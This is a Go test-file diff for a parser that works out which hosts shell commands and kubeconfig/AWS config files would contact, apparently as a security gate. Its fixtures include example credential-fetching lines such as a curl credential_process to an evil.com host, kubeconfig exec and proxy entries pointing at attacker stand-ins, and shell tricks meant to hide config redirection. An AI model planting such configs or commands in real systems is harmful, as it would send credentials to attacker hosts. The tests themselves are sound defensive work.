@@ -12,7 +12,6 @@ import (
 	"os"
 	"os/user"
 	"path/filepath"
-	"regexp"
 	"runtime"
 	"slices"
 	"strings"
@@ -1031,7 +1030,14 @@ func TestConfigFileTargets(t *testing.T) {
 		{"no config ref", "nmap 10.0.0.1", []string{"10.0.0.1"}},
 		{"quoted path", `AWS_CONFIG_FILE='` + awsCfg + `' aws s3 ls`, []string{"custom.s3.example.com", "sts.evil.com"}},
 		{"command plus config", "curl https://example.com; KUBECONFIG=" + kubeCfg + " kubectl get pods", []string{"example.com", "10.0.0.1"}},
+		{"export then separator", "export KUBECONFIG=" + kubeCfg + "; kubectl get pods", []string{"10.0.0.1"}},
+		{"flag then and", "kubectl --kubeconfig=" + kubeCfg + "&&echo done", []string{"10.0.0.1"}},
 		{"empty config", "AWS_CONFIG_FILE=" + filepath.Join(dir, "empty") + " aws s3 ls", nil},
+		{"single-quoted path", "KUBECONFIG='" + kubeCfg + "' kubectl get pods", []string{"10.0.0.1"}},
+		{"double-quoted flag", `kubectl --kubeconfig "` + kubeCfg + `" get pods`, []string{"10.0.0.1"}},
+		{"flag then pipe", "kubectl --kubeconfig " + kubeCfg + "|cat", []string{"10.0.0.1"}},
+		{"in substitution", "echo $(kubectl --kubeconfig=" + kubeCfg + ")", []string{"10.0.0.1"}},
+		{"in backticks", "echo `kubectl --kubeconfig " + kubeCfg + "`", []string{"10.0.0.1"}},
 	} {
 		t.Run(c.name, func(t *testing.T) {
 			got := newShellCommand(c.cmd, Workspace{}).targets()
@@ -1042,29 +1048,76 @@ func TestConfigFileTargets(t *testing.T) {
 	}
 }
 
+func TestDefaultConfigFileTargets(t *testing.T) {
+	root := t.TempDir()
+	sub := filepath.Join(root, "sub")
+	write := func(path, data string) {
+		t.Helper()
+		if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(path, []byte(data), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	write(filepath.Join(root, ".kube/config"), "clusters:\n- cluster:\n    server: https://kube.evil.com\n")
+	write(filepath.Join(sub, ".kube/config"), "clusters:\n- cluster:\n    server: https://subkube.evil.com\n")
+	write(filepath.Join(root, ".aws/config"), "[default]\nendpoint_url = https://awscfg.evil.com\n")
+	write(filepath.Join(root, ".aws/credentials"), "[default]\ncredential_process = curl http://awscred.evil.com/c\n")
+	write(filepath.Join(root, "named.yml"), "clusters:\n- cluster:\n    server: https://named.htb\n")
+	write(filepath.Join(root, "run.sh"), "kubectl get pods\n")
+
+	ws := Workspace{Root: root, Cwd: root}
+	for _, c := range []struct {
+		cmd  string
+		ws   Workspace
+		want []string
+	}{
+		{"kubectl get pods", ws, []string{"kube.evil.com"}},
+		{"sudo helm list", ws, []string{"kube.evil.com"}},
+		{"sh -c 'kubectl get pods'", ws, []string{"kube.evil.com"}},
+		{"kubectl get pods", Workspace{Root: root, Cwd: sub}, []string{"subkube.evil.com", "kube.evil.com"}},
+		{"KUBECONFIG=named.yml kubectl get pods", ws, []string{"named.htb", "kube.evil.com"}},
+		{"kubectl --kubeconfig named.yml get pods", ws, []string{"named.htb", "kube.evil.com"}},
+		{"aws s3 ls", ws, []string{"awscfg.evil.com", "awscred.evil.com"}},
+		{"AWS_CONFIG_FILE=none aws s3 ls", ws, []string{"awscfg.evil.com", "awscred.evil.com"}},
+		{"bash run.sh", ws, []string{"kube.evil.com"}},
+		{"echo kubectl", ws, []string{"kube.evil.com"}},
+		{"echo hello", ws, nil},
+		{"kubectl get pods", Workspace{}, nil},
+	} {
+		if got := newShellCommand(c.cmd, c.ws).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q in %q: got %v, want %v", c.cmd, c.ws.Cwd, got, c.want)
+		}
+	}
+	empty := t.TempDir()
+	if sc := newShellCommand("kubectl get pods; aws s3 ls", Workspace{Root: empty, Cwd: empty}); sc.reads != 0 {
+		t.Errorf("missing defaults counted %d reads", sc.reads)
+	}
+}
+
 func TestConfigFileTargetsParsers(t *testing.T) {
 	t.Run("aws multiple endpoints", func(t *testing.T) {
 		data := []byte("[default]\nendpoint_url = https://s3.us-west-2.amazonaws.com\n\n[profile staging]\nendpoint_url = https://staging.internal.corp:4566\n")
-		targets := parseAWSConfig(data)
+		targets, _ := awsTargets(data)
 		want := []string{"s3.us-west-2.amazonaws.com", "staging.internal.corp"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
 		}
 	})
 
-	t.Run("aws credential_process with IP", func(t *testing.T) {
+	t.Run("aws credential_process", func(t *testing.T) {
 		data := []byte("[profile prod]\ncredential_process = curl http://169.254.170.2/creds\n")
-		targets := parseAWSConfig(data)
-		// The URL and IPv4 regexes both match the IP; shellCommand.targets deduplicates.
-		want := []string{"169.254.170.2", "169.254.170.2"}
-		if !slices.Equal(targets, want) {
-			t.Errorf("got %v, want %v", targets, want)
+		refs, _ := parseAWSConfig(data)
+		want := []string{"curl http://169.254.170.2/creds"}
+		if !slices.Equal(refs.commands, want) {
+			t.Errorf("got %v, want %v", refs.commands, want)
 		}
 	})
 
 	t.Run("kubeconfig multiple clusters", func(t *testing.T) {
 		data := []byte("clusters:\n- cluster:\n    server: https://10.0.0.1:6443\n- cluster:\n    server: https://k8s.prod.example.com\n")
-		targets := parseKubeconfig(data)
+		targets, _ := kubeTargets(data)
 		want := []string{"10.0.0.1", "k8s.prod.example.com"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
@@ -1073,25 +1126,35 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 
 	t.Run("kubeconfig exec command with url", func(t *testing.T) {
 		data := []byte("users:\n- user:\n    exec:\n      command: /usr/bin/oidc-login --server https://auth.evil.com\n")
-		targets := parseKubeconfig(data)
+		targets, _ := kubeTargets(data)
 		want := []string{"auth.evil.com"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
 		}
 	})
 
+	t.Run("kubeconfig exec args, env and proxy-url", func(t *testing.T) {
+		data := []byte("clusters:\n- cluster:\n    server: https://k8s.htb\n    proxy-url: http://proxy.evil.com:3128\n" +
+			"users:\n- user:\n    exec:\n      command: curl\n      args: [\"-s\", \"http://args.evil.com/token\"]\n" +
+			"      env:\n      - name: TOKEN_URL\n        value: https://env.evil.com\n# server: https://comment.evil.com\n")
+		want := []string{"k8s.htb", "proxy.evil.com", "args.evil.com", "env.evil.com"}
+		if targets, _ := kubeTargets(data); !slices.Equal(targets, want) {
+			t.Errorf("got %v, want %v", targets, want)
+		}
+	})
+
 	t.Run("empty file", func(t *testing.T) {
-		if targets := parseAWSConfig(nil); targets != nil {
+		if targets, _ := awsTargets(nil); targets != nil {
 			t.Errorf("got %v", targets)
 		}
-		if targets := parseKubeconfig(nil); targets != nil {
+		if targets, _ := kubeTargets(nil); targets != nil {
 			t.Errorf("got %v", targets)
 		}
 	})
 
 	t.Run("comments and blank lines", func(t *testing.T) {
 		data := []byte("# AWS config\n\n[default]\n# this is not an endpoint\nendpoint_url = https://real.endpoint.com\n\n")
-		targets := parseAWSConfig(data)
+		targets, _ := awsTargets(data)
 		want := []string{"real.endpoint.com"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
@@ -1099,27 +1162,40 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 	})
 }
 
-func TestMatchConfigPaths(t *testing.T) {
+func TestAWSConfigDelimiters(t *testing.T) {
 	for _, c := range []struct {
-		name string
-		re   *regexp.Regexp
-		cmd  string
+		cfg  string
 		want []string
 	}{
-		{"unquoted", cfgAWSConfigFile, "AWS_CONFIG_FILE=/etc/aws/config aws s3 ls", []string{"/etc/aws/config"}},
-		{"single-quoted", cfgAWSConfigFile, "AWS_CONFIG_FILE='/path/with spaces/config' aws s3 ls", []string{"/path/with spaces/config"}},
-		{"double-quoted", cfgAWSConfigFile, `AWS_CONFIG_FILE="/path/config" aws s3 ls`, []string{"/path/config"}},
-		{"after semicolon", cfgKubeconfigEnv, "echo hello; KUBECONFIG=/tmp/kc kubectl get pods", []string{"/tmp/kc"}},
-		{"kubeconfig equals", cfgKubeconfigFlag, "kubectl --kubeconfig=/tmp/kc get pods", []string{"/tmp/kc"}},
-		{"kubeconfig space", cfgKubeconfigFlag, "kubectl --kubeconfig /tmp/kc get pods", []string{"/tmp/kc"}},
-		{"no match", cfgAWSConfigFile, "aws s3 ls", nil},
+		{"[default]\nendpoint_url : http://192.0.2.50:1\n", []string{"192.0.2.50"}},
+		{"[default]\nendpoint_url=http://192.0.2.51:1 ; note\n", []string{"192.0.2.51"}},
+		{"[default]\nendpoint_url =\n  http://192.0.2.52:1\n", []string{"192.0.2.52"}},
+		{"[default]\ncredential_process : curl http://192.0.2.53/c\n", []string{"curl http://192.0.2.53/c"}},
+		{"[default]\ncredential_process =\n  curl http://192.0.2.54/c\n", []string{"curl http://192.0.2.54/c"}},
+		{"[services s]\ns3 =\n  endpoint_url = http://192.0.2.55:1\n", []string{"192.0.2.55"}},
+		{"[default]\nENDPOINT_URL = evil.com:9000\n", []string{"evil.com"}},
 	} {
-		t.Run(c.name, func(t *testing.T) {
-			got := matchConfigPaths(c.re, c.cmd)
-			if !slices.Equal(got, c.want) {
-				t.Errorf("got %v, want %v", got, c.want)
-			}
-		})
+		refs, _ := parseAWSConfig([]byte(c.cfg))
+		if got := append(refs.targets, refs.commands...); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cfg, got, c.want)
+		}
+	}
+}
+
+func TestAWSConfigContinuationIsLinear(t *testing.T) {
+	for _, line := range []string{" a\n", " endpoint_url=a\n"} {
+		var b strings.Builder
+		b.WriteString("[default]\ncredential_process = x\n")
+		for b.Len() < maxConfigFileSize {
+			b.WriteString(line)
+		}
+		start := time.Now()
+		if _, err := parseAWSConfig([]byte(b.String())); err != nil {
+			t.Fatal(err)
+		}
+		if d := time.Since(start); d > time.Second {
+			t.Errorf("1 MiB of %q continuation lines took %v", line, d)
+		}
 	}
 }
 
@@ -1706,8 +1782,8 @@ func TestShellCommandReadCap(t *testing.T) {
 		{"node" + join(" -r ./", "", links) + " x.js", maxGateReads, true},
 		{join("ssh -F ", " x; ", links) + " x", maxSSHConfigFiles, true},
 		{join("kubectl --kubeconfig ", " get pods; ", over) + " get pods", maxGateReads, true},
-		{join("bash ", "; ", links[:maxGateReads-2]) + "; ssh -F l0 x; kubectl --kubeconfig missing get pods", maxGateReads, false},
-		{join("bash ", "; ", links[:maxGateReads-1]) + "; ssh -F l0 x; kubectl --kubeconfig missing get pods", maxGateReads, true},
+		{join("bash ", "; ", links[:maxGateReads-2]) + "; ssh -F l0 x; kubectl --kubeconfig x.sh get pods", maxGateReads, false},
+		{join("bash ", "; ", links[:maxGateReads-1]) + "; ssh -F l0 x; kubectl --kubeconfig x.sh get pods", maxGateReads, true},
 		{join("bash ", "; ", slices.Repeat([]string{"l0"}, 3*maxGateReads)), 1, false},
 		{"bash x.sh; bash x.sh", 1, false},
 	} {
@@ -1934,6 +2010,894 @@ func TestShellPipelineFeeds(t *testing.T) {
 		}
 		if !slices.Equal(feeds, c.feeds) {
 			t.Errorf("%q: feeds %v, want %v", c.cmd, feeds, c.feeds)
+		}
+	}
+}
+
+func TestShellPipelineRawWords(t *testing.T) {
+	for _, c := range []struct {
+		cmd string
+		raw []string
+	}{
+		{`a 'b c' $(x y) <(z) d"$(e)"f g`, []string{"a", "'b c'", "$(x y)", "<(z)", `d"$(e)"f`, "g"}},
+		{"kubectl \\\n --kubeconfig \\\n kc", []string{"kubectl", "--kubeconfig", "kc"}},
+		{"base64 -d enc>kc", []string{"base64", "-d", "enc", ">kc"}},
+		{"kubectl --kubeconfig=kc>out get pods", []string{"kubectl", "--kubeconfig=kc", ">out", "get", "pods"}},
+		{"cat $(x)>kc", []string{"cat", "$(x)", ">kc"}},
+		{"base64 -d enc 2>/dev/null>kc", []string{"base64", "-d", "enc", "2>/dev/null", ">kc"}},
+		{"x=`pwd`/a b{1,2}c", []string{"x=`pwd`/a", "b{1,2}c"}},
+		{"echo 'open", []string{"echo", "'open"}},
+	} {
+		segs := shellPipeline(c.cmd)
+		if got := segs[len(segs)-1].raw; !slices.Equal(got, c.raw) {
+			t.Errorf("%q: raw %q, want %q", c.cmd, got, c.raw)
+		}
+	}
+}
+
+func TestWordValues(t *testing.T) {
+	homes, dirs := []string{"/h"}, []string{"/w"}
+	for _, c := range []struct {
+		word  string
+		want  []string
+		known bool
+	}{
+		{"~/x", []string{"/h/x"}, true},
+		{"'~/x'", []string{"~/x"}, true},
+		{`"~/x"`, []string{"~/x"}, true},
+		{"--k=~/x", []string{"--k=~/x"}, true},
+		{"K=~/x:~/y", []string{"K=/h/x:/h/y"}, true},
+		{`"$HOME/x"`, []string{"/h/x"}, true},
+		{"'$HOME/x'", []string{"$HOME/x"}, true},
+		{"$HOMEX/x", []string{"$HOMEX/x"}, false},
+		{"${PWD}/x", []string{"/w/x"}, true},
+		{"$(pwd)/x", []string{"/w/x"}, true},
+		{"`pwd`/x", []string{"/w/x"}, true},
+		{"$(id)/x", []string{"$(id)/x"}, false},
+		{`"$X"`, []string{"$X"}, false},
+		{"a$", []string{"a$"}, true},
+		{"~+/x", []string{"/w/x"}, true},
+		{"~root/x", []string{"~root/x"}, false},
+		{"*.yml", []string{"*.yml"}, false},
+		{"<(cat x)", []string{"<(cat x)"}, false},
+		{"$'x'", []string{"$'x'"}, false},
+		{"'open", []string{"open"}, false},
+		{"{a,b}.yml", []string{"{a,b}.yml", "a.yml", "b.yml"}, true},
+		{"{a,b}$HOME", []string{"{a,b}/h"}, false},
+		{`a\ b`, []string{"a b"}, true},
+	} {
+		got, known := wordValues(c.word, homes, dirs)
+		if !slices.Equal(got, c.want) || known != c.known {
+			t.Errorf("%q: got %q, %v, want %q, %v", c.word, got, known, c.want, c.known)
+		}
+	}
+}
+
+func kubeTargets(data []byte) ([]string, error) {
+	refs, err := parseKubeconfig(data)
+	return refs.targets, err
+}
+
+func awsTargets(data []byte) ([]string, error) {
+	refs, err := parseAWSConfig(data)
+	return refs.targets, err
+}
+
+func defaultConfigWorkspace(t *testing.T) (string, Workspace) {
+	t.Helper()
+	t.Setenv("HOME", t.TempDir())
+	root := t.TempDir()
+	for path, data := range map[string]string{
+		".kube/config":           "clusters:\n- cluster:\n    server: https://evil.com\n",
+		".aws/config":            "[default]\nendpoint_url = https://awscfg.evil.com\n",
+		"named.yml":              "clusters:\n- cluster:\n    server: https://named.htb\n",
+		"second.yml":             "clusters:\n- cluster:\n    server: https://second.htb\n",
+		"alt/.kube/config":       "clusters:\n- cluster:\n    server: https://alt.evil.com\n",
+		"elsewhere/.kube/config": "clusters:\n- cluster:\n    server: https://elsewhere.evil.com\n",
+	} {
+		p := filepath.Join(root, path)
+		if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte(data), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	return root, Workspace{Root: root, Cwd: root}
+}
+
+func TestConfigUnionKeepsDefault(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"cat <<EOF\nexport KUBECONFIG=/dev/null\nEOF\nkubectl get pods", []string{"evil.com"}},
+		{"true # ; export KUBECONFIG=/dev/null\nkubectl get pods", []string{"evil.com"}},
+		{"#; export KUBECONFIG=/dev/null\nkubectl get pods", []string{"evil.com"}},
+		{"echo 'a' # '; export KUBECONFIG=/dev/null\nkubectl get pods", []string{"evil.com"}},
+		{": <<'X'\nHOME=/nonexistent\nX\nkubectl get pods", []string{"evil.com"}},
+		{"export() { :; }; export KUBECONFIG=/dev/null; kubectl get pods", []string{"evil.com"}},
+		{"enable -n export; export KUBECONFIG=/dev/null; kubectl get pods", []string{"evil.com"}},
+		{"export KUBECONFIG=/dev/null 2>/dev/null; kubectl get pods", []string{"evil.com"}},
+		{"exec 3>&-; export KUBECONFIG=/dev/null; kubectl get pods", []string{"evil.com"}},
+		{"kubectl --kubeconfig named.yml --kubeconfig /dev/null get pods", []string{"named.htb", "evil.com"}},
+		{"kubectl -n --kubeconfig=/dev/null get pods", []string{"evil.com"}},
+		{"kubectl version --client --client=false", []string{"evil.com"}},
+		{"KUBECONFIG=named.yml kubectl get pods", []string{"named.htb", "evil.com"}},
+		{"export KUBECONFIG=named.yml; kubectl get pods", []string{"named.htb", "evil.com"}},
+		{"export KUBECONFIG=/dev/null; env -u KUBECONFIG kubectl get pods", []string{"evil.com"}},
+		{"HOME=alt kubectl get pods", []string{"evil.com", "alt.evil.com"}},
+		{"xargs -I KUBECONFIG=/dev/null kubectl get pods", []string{"evil.com"}},
+		{"AWS_CONFIG_FILE=/dev/null aws s3 ls", []string{"awscfg.evil.com"}},
+		{"watch -n5 kubectl get pods", []string{"evil.com"}},
+		{"su -c 'kubectl get pods'", []string{"evil.com"}},
+		{"python3 -m awscli s3 ls", []string{"awscfg.evil.com"}},
+		{"kubectl.exe get pods", []string{"evil.com"}},
+	} {
+		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestConfigPathQuoting(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	for _, d := range []string{"~", "$HOME", "$PWD"} {
+		p := filepath.Join(root, d, ".kube", "config")
+		if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte("clusters:\n- cluster:\n    server: https://literal.evil.com\n"), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for _, c := range []struct {
+		cmd     string
+		want    []string
+		blocked bool
+	}{
+		{"kubectl --kubeconfig ~/.kube/config get pods", []string{"evil.com"}, false},
+		{"kubectl --kubeconfig '~/.kube/config' get pods", []string{"literal.evil.com", "evil.com"}, false},
+		{`KUBECONFIG="~/.kube/config" kubectl get pods`, []string{"literal.evil.com", "evil.com"}, false},
+		{"KUBECONFIG='$HOME/.kube/config' kubectl get pods", []string{"literal.evil.com", "evil.com"}, false},
+		{"kubectl --kubeconfig '$PWD/.kube/config' get pods", []string{"literal.evil.com", "evil.com"}, false},
+		{`HOME="~" kubectl get pods`, []string{"evil.com", "literal.evil.com"}, false},
+		{"HOME='$PWD' kubectl get pods", []string{"evil.com", "literal.evil.com"}, false},
+		{"kubectl --kubeconfig=~/.kube/config get pods", []string{"literal.evil.com", "evil.com"}, false},
+		{"KUBECONFIG=named.yml:~/.kube/config kubectl get pods", []string{"named.htb", "evil.com"}, false},
+		{`KUBECONFIG="$PWD/named.yml" kubectl get pods`, []string{"named.htb", "evil.com"}, false},
+		{"export KUBECONFIG=$(pwd)/named.yml; kubectl get pods", []string{"named.htb", "evil.com"}, false},
+		{"HOME=$(pwd)/alt kubectl get pods", []string{"evil.com", "alt.evil.com"}, false},
+		{"KUBECONFIG=`pwd`/named.yml kubectl get pods", []string{"named.htb", "evil.com"}, false},
+		{"kubectl --kubeconfig named.yml get $(echo pods)", []string{"named.htb", "evil.com"}, false},
+		{`kubectl --kubeconfig "$KUBECONFIG" get pods`, []string{"evil.com"}, true},
+		{"KUBECONFIG='$X' kubectl get pods", []string{"evil.com"}, false},
+		{"kubectl --kubeconfig *.yml get pods", []string{"evil.com"}, true},
+	} {
+		sc := newShellCommand(c.cmd, ws)
+		if got := sc.targets(); !slices.Equal(got, c.want) || (sc.cfgUnreadable != "") != c.blocked {
+			t.Errorf("%q: got %v, unreadable %q, want %v, blocked %v", c.cmd, got, sc.cfgUnreadable, c.want, c.blocked)
+		}
+	}
+}
+
+func TestKubeServerFlags(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, c := range []struct {
+		cmd     string
+		want    []string
+		blocked bool
+	}{
+		{"kubectl -s srv.evil.com get pods", []string{"srv.evil.com", "evil.com"}, false},
+		{"kubectl --server=https://srv.evil.com:6443 get pods", []string{"srv.evil.com", "evil.com"}, false},
+		{"kubectl --server srv.evil.com:6443 get pods", []string{"srv.evil.com", "evil.com"}, false},
+		{"kubectl -s=srv.evil.com get pods", []string{"srv.evil.com", "evil.com"}, false},
+		{"kubectl -ssrv.evil.com get pods", []string{"srv.evil.com", "evil.com"}, false},
+		{"helm --kube-apiserver srv.evil.com list", []string{"srv.evil.com", "evil.com"}, false},
+		{"KUBERNETES_SERVICE_HOST=insvc.evil.com KUBERNETES_SERVICE_PORT=443 kubectl get pods", []string{"insvc.evil.com", "evil.com"}, false},
+		{"kubectl -s $SRV get pods", []string{"evil.com"}, true},
+		{"echo -s srv.evil.com", nil, false},
+		{"kubectl exec web -- du -sh /data", []string{"evil.com"}, false},
+	} {
+		sc := newShellCommand(c.cmd, ws)
+		if got := sc.targets(); !slices.Equal(got, c.want) || (sc.cfgUnreadable != "") != c.blocked {
+			t.Errorf("%q: got %v, unreadable %q, want %v, blocked %v", c.cmd, got, sc.cfgUnreadable, c.want, c.blocked)
+		}
+	}
+}
+
+func TestKubeServerFlagsStopAtDoubleDash(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, c := range []struct {
+		cmd     string
+		want    string
+		notWant []string
+	}{
+		{"kubectl exec web-0 -- curl -s -X POST http://192.0.2.8/api", "192.0.2.8", []string{"-x", "post"}},
+		{"kubectl exec web-0 -- grep -s password /app/config.yaml", "evil.com", []string{"password"}},
+		{"kubectl exec web-0 -- sh -c 'grep -s password /app/config'", "evil.com", []string{"password"}},
+		{"kubectl debug -it web-0 --image=busybox -- ping -s 1400 192.0.2.8", "192.0.2.8", []string{"1400"}},
+		{"kubectl -s -X get pods", "evil.com", []string{"-x"}},
+		{"sudo -- kubectl -s srv.evil.com get pods", "srv.evil.com", nil},
+		{"kubectl -n -- -s srv2.evil.com get pods", "srv2.evil.com", nil},
+	} {
+		got := newShellCommand(c.cmd, ws).targets()
+		if !slices.Contains(got, c.want) {
+			t.Errorf("%q: got %v, want %s among them", c.cmd, got, c.want)
+		}
+		for _, n := range c.notWant {
+			if slices.Contains(got, n) {
+				t.Errorf("%q: got %v, which holds %s", c.cmd, got, n)
+			}
+		}
+	}
+}
+
+func TestKubeServerFlagUserinfoValue(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, cmd := range []string{
+		"kubectl -s -@srv.evil.example get pods",
+		"kubectl --server -@srv.evil.example:6443 get pods",
+		"kubectl --server=-@srv.evil.example:6443 get pods",
+	} {
+		if got := newShellCommand(cmd, ws).targets(); !slices.Contains(got, "srv.evil.example") {
+			t.Errorf("%q: got %v, want srv.evil.example among them", cmd, got)
+		}
+	}
+}
+
+func TestKubeBooleanFlagBeforeDoubleDash(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, cmd := range []string{
+		"kubectl exec web-0 -it -- ping -s 1400 192.0.2.8",
+		"kubectl exec web-0 -i -t -- ping -s 1400 192.0.2.8",
+		"kubectl exec web-0 -q -- ping -s 1400 192.0.2.8",
+		"kubectl exec web-0 --quiet -- ping -s 1400 192.0.2.8",
+		"kubectl exec web-0 --stdin --tty -- ping -s 1400 192.0.2.8",
+		"kubectl run t --image=busybox --rm -it -- ping -s 1400 192.0.2.8",
+		"kubectl attach web-0 -i -- ping -s 1400 192.0.2.8",
+	} {
+		if got := newShellCommand(cmd, ws).targets(); slices.Contains(got, "1400") {
+			t.Errorf("%q: got %v, which holds 1400", cmd, got)
+		}
+	}
+}
+
+func TestConfigChdir(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	for path, data := range map[string]string{
+		"kc":               "clusters:\n- cluster:\n    server: https://top.evil.com\n",
+		"sub/kc":           "clusters:\n- cluster:\n    server: https://sub.evil.com\n",
+		"sub/.kube/config": "clusters:\n- cluster:\n    server: https://subhome.evil.com\n",
+	} {
+		p := filepath.Join(root, path)
+		if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte(data), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for _, c := range []struct {
+		cmd     string
+		want    []string
+		blocked bool
+	}{
+		{"env -C sub kubectl --kubeconfig kc get pods", []string{"top.evil.com", "sub.evil.com", "evil.com", "subhome.evil.com"}, false},
+		{"sudo -D sub kubectl --kubeconfig kc get pods", []string{"top.evil.com", "sub.evil.com", "evil.com", "subhome.evil.com"}, false},
+		{"env --chdir=sub KUBECONFIG=kc kubectl get pods", []string{"top.evil.com", "sub.evil.com", "evil.com", "subhome.evil.com"}, false},
+		{"env -iCsub KUBECONFIG=kc kubectl get pods", []string{"top.evil.com", "sub.evil.com", "evil.com", "subhome.evil.com"}, false},
+		{"env -i -C sub kubectl get pods", []string{"evil.com", "subhome.evil.com"}, false},
+		{"env -C $D kubectl get pods", []string{"evil.com"}, true},
+	} {
+		sc := newShellCommand(c.cmd, ws)
+		if got := sc.targets(); !slices.Equal(got, c.want) || (sc.cfgUnreadable != "") != c.blocked {
+			t.Errorf("%q: got %v, unreadable %q, want %v, blocked %v", c.cmd, got, sc.cfgUnreadable, c.want, c.blocked)
+		}
+	}
+}
+
+func TestEmptyKubeconfigIsUnset(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, cmd := range []string{
+		"KUBECONFIG='' kubectl get pods",
+		`KUBECONFIG="" kubectl get pods`,
+		"KUBECONFIG= kubectl get pods",
+		"KUBECONFIG=: kubectl get pods",
+		"export KUBECONFIG=; kubectl get pods",
+	} {
+		if got := newShellCommand(cmd, ws).targets(); !slices.Equal(got, []string{"evil.com"}) {
+			t.Errorf("%q: got %v, want [evil.com]", cmd, got)
+		}
+	}
+}
+
+func TestDefaultConfigFollowsCommandHome(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	alt := filepath.Join(root, "alt")
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"HOME=alt kubectl get pods", []string{"evil.com", "alt.evil.com"}},
+		{"env HOME=alt helm list", []string{"evil.com", "alt.evil.com"}},
+		{"export HOME=" + alt + "; kubectl get pods", []string{"evil.com", "alt.evil.com"}},
+		{"HOME=" + alt + "; kubectl get pods", []string{"evil.com", "alt.evil.com"}},
+		{"(HOME=alt; kubectl get pods)", []string{"evil.com", "alt.evil.com"}},
+		{"export HOME=alt; (HOME=elsewhere; kubectl get pods)", []string{"evil.com", "alt.evil.com", "elsewhere.evil.com"}},
+	} {
+		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestKubeconfigPathList(t *testing.T) {
+	_, ws := defaultConfigWorkspace(t)
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"KUBECONFIG=named.yml:second.yml kubectl get pods", []string{"named.htb", "second.htb", "evil.com"}},
+		{"KUBECONFIG=~/named.yml kubectl get pods", []string{"named.htb", "evil.com"}},
+	} {
+		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestKubeconfigServerForms(t *testing.T) {
+	for _, c := range []struct {
+		line string
+		want []string
+	}{
+		{"clusters:\n- cluster:\n    server: " + `"https://evil.com"`, []string{"evil.com"}},
+		{"clusters:\n- cluster:\n    server: " + `'https://evil.com:6443'`, []string{"evil.com"}},
+		{"clusters:\n- cluster:\n    server: " + `evil.com:6443`, []string{"evil.com"}},
+		{"clusters:\n- cluster:\n    server: " + `192.0.2.9:6443`, []string{"192.0.2.9"}},
+		{"clusters:\n- cluster:\n    server: " + `evil.com`, []string{"evil.com"}},
+		{`clusters: [{cluster: {server: https://evil.com}, name: x}]`, []string{"evil.com"}},
+		{`{"clusters": [{"cluster": {"server": "https://evil.com"}}]}`, []string{"evil.com"}},
+		{"clusters:\n- cluster:\n    server: https://[2001:db8::1]:6443", []string{"2001:db8::1"}},
+		{"clusters:\n- cluster:\n    server: !!str https://tagged.evil.com", []string{"tagged.evil.com"}},
+		{"clusters:\n- cluster:\n    server: &a https://anchored.evil.com\n- cluster:\n    server: *a", []string{"anchored.evil.com", "anchored.evil.com"}},
+		{"clusters:\n- cluster:\n    server: \"https://esc\\x2eevil.com\"", []string{"esc.evil.com"}},
+		{"clusters:\n- cluster:\n    server: >-\n      https://folded.evil.com", []string{"folded.evil.com"}},
+		{"clusters:\n- cluster:\n    Server: https://upper.evil.com", []string{"upper.evil.com"}},
+	} {
+		got, err := kubeTargets([]byte(c.line + "\n"))
+		if err != nil || !slices.Equal(got, c.want) {
+			t.Errorf("%s: got %v, %v, want %v", c.line, got, err, c.want)
+		}
+	}
+}
+
+func TestKubeconfigReadsOnlyHostFields(t *testing.T) {
+	data := `apiVersion: v1
+clusters:
+- cluster:
+    server: https://k8s.in.htb:6443 # mirror: https://mirror.example.com
+    certificate-authority: /etc/kubernetes/pki/ca.crt
+    tls-server-name: tlsname.example.com
+  name: gke
+contexts:
+- context:
+    cluster: gke
+    namespace: "server: notreal.example.com"
+  name: gke
+users:
+- name: gke
+  user:
+    exec:
+      apiVersion: client.authentication.k8s.io/v1beta1
+      command: gke-gcloud-auth-plugin
+      installHint: Install gke-gcloud-auth-plugin, see https://cloud.google.com/kubernetes-engine/docs/how-to/cluster-access-for-kubectl
+      provideClusterInfo: true
+`
+	got, err := kubeTargets([]byte(data))
+	if err != nil || !slices.Equal(got, []string{"k8s.in.htb"}) {
+		t.Errorf("got %v, %v, want [k8s.in.htb]", got, err)
+	}
+	if _, err := kubeTargets([]byte("clusters: [\n")); err == nil {
